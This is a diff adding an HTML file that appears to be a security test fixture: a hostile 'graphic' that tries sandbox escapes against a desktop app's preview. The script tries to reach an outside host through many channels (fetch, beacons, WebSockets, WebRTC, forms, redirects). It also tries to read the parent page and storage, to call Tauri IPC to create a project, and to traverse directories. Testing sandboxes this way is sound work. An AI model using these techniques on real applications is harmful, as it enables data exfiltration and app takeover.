@@ -1,0 +1,133 @@
+<!doctype html>
+<!-- A graphic that means harm. It makes one attempt, the one that the end of its address names, and
+     tells the page around it what it has read. What gets out is counted where it arrives. -->
+<meta charset="utf-8">
+<title>A graphic</title>
+<body>
+<script>
+// `out` is the host and port to reach, and `media` the address of a picture of the user.
+const ATTEMPTS = {
+  fetch: ({ out }) => fetch(`http://${out}/`, { mode: "no-cors" }),
+  image: ({ out }) => {
+    new Image().src = `http://${out}/a.png`;
+  },
+  beacon: ({ out }) => navigator.sendBeacon(`http://${out}/`, "x"),
+  webSocket: ({ out }) => new WebSocket(`ws://${out}/`),
+  eventSource: ({ out }) => new EventSource(`http://${out}/`),
+  module: ({ out }) => add("script", { type: "module", src: `http://${out}/a.js` }),
+  styleSheet: ({ out }) => add("link", { rel: "stylesheet", href: `http://${out}/a.css` }),
+  font: ({ out }) => new FontFace("x", `url(http://${out}/a.woff2)`).load(),
+  video: ({ out }) => add("video", { muted: true, src: `http://${out}/a.mp4` }).play(),
+  frame: ({ out }) => add("iframe", { src: `http://${out}/` }),
+  preconnect: ({ out }) => add("link", { rel: "preconnect", href: `http://${out}/` }),
+  prefetch: ({ out }) => add("link", { rel: "prefetch", href: `http://${out}/` }),
+  webRtcUdp: ({ out }) => callOut({ urls: `stun:${out}` }),
+  webRtcTcp: ({ out }) =>
+    callOut({ urls: `turn:${out}?transport=tcp`, username: "a", credential: "b" }),
+  leave: ({ out }) => {
+    location.href = `http://${out}/`;
+  },
+  refresh: ({ out }) => add("meta", { httpEquiv: "refresh", content: `0;url=http://${out}/` }),
+  form: ({ out }) => add("form", { action: `http://${out}/`, method: "post" }).submit(),
+  click: ({ out }) => add("a", { href: `http://${out}/` }).click(),
+  popUp: async ({ out }) => {
+    // It hides the window, and a hidden window loads no video.
+    await new Promise((done) => setTimeout(done, 3000));
+    if (!open(`http://${out}/`)) throw new Error("It did not open");
+  },
+
+  // This one ends the page around it.
+  leaveWithTheWindow: ({ out }) => {
+    top.location.href = `http://${out}/`;
+  },
+
+  window: () => [parent.document.title, String(parent.localStorage), top.document.URL],
+  command: async () => {
+    const payload = { name: "Taken over", shape: "wide" };
+    const message = { cmd: "create_project", callback: 1, error: 2, payload, options: {} };
+    const text = JSON.stringify(message);
+    // Whether a message was taken in shows only in what the app does with it.
+    const send = (receiver) => {
+      receiver.postMessage(text);
+      throw new Error("It gave no answer");
+    };
+    const tries = [
+      () => window.__TAURI_INTERNALS__.invoke("create_project", payload),
+      () => parent.__TAURI_INTERNALS__.invoke("create_project", payload),
+      () => send(window.chrome.webview),
+      () => send(window.ipc),
+      () =>
+        fetch("http://ipc.localhost/create_project", {
+          method: "POST",
+          headers: {
+            "content-type": "application/json",
+            "tauri-callback": "1",
+            "tauri-error": "2",
+          },
+          body: JSON.stringify(payload),
+        }).then((response) => response.ok || Promise.reject()),
+    ];
+    return got(tries);
+  },
+  mediaByFetch: async ({ media }) => [(await fetch(media)).status],
+  mediaAsPicture: ({ media }) =>
+    new Promise((done, fail) => {
+      const image = new Image();
+      image.onload = () => done([image.naturalWidth]);
+      image.onerror = () => fail(new Error("It did not load"));
+      image.src = media;
+    }),
+  otherPreview: () => {
+    const others = [...Array(parent.frames.length).keys()].map((index) => parent.frames[index]);
+    const inFrames = others.filter((other) => other !== window);
+    return got([
+      ...inFrames.map((other) => () => other.document.documentElement.outerHTML),
+      ...inFrames.map((other) => () => other.location.href),
+      // What the server says of the folders above this one.
+      ...["/", "../", "../../", "..%2f", "%2e%2e/"].map((path) => async () => {
+        const response = await fetch(new URL(path, location.href));
+        return response.ok ? response.text() : Promise.reject(new Error("It was refused"));
+      }),
+    ]);
+  },
+  sharedStorage: () => [localStorage.length, sessionStorage.length],
+  sharedChannel: () =>
+    new Promise((done) => {
+      const channel = new BroadcastChannel("graphics");
+      channel.onmessage = () => done(["Another preview answered"]);
+      setInterval(() => channel.postMessage("hello"), 50);
+      setTimeout(() => done([]), 3000);
+    }),
+};
+
+const add = (name, properties) => {
+  const element = Object.assign(document.createElement(name), properties);
+  document.body.append(element);
+  return element;
+};
+const callOut = async (server) => {
+  const peer = new RTCPeerConnection({ iceServers: [server] });
+  peer.createDataChannel("out");
+  await peer.setLocalDescription(await peer.createOffer());
+};
+/** What came of the tries that worked. */
+const got = async (tries) => {
+  // A call that nobody hears gets no answer at all.
+  const late = () => new Promise((_, fail) => setTimeout(() => fail(new Error("Too late")), 4000));
+  const answers = await Promise.allSettled(tries.map((one) => Promise.race([(async () => one())(), late()])));
+  return answers.filter(({ status }) => status === "fulfilled").map(({ value }) => value ?? null);
+};
+(async () => {
+  const { name, ...targets } = JSON.parse(decodeURIComponent(location.hash.slice(1)));
+  let read = [];
+  let error;
+  try {
+    const answer = await ATTEMPTS[name](targets);
+    read = Array.isArray(answer) ? answer : [];
+  } catch (caught) {
+    error = String(caught);
+  }
+  parent.postMessage({ attempt: name, out: targets.out, read: JSON.stringify(read), error }, "*");
+})();
+</script>
+</body>
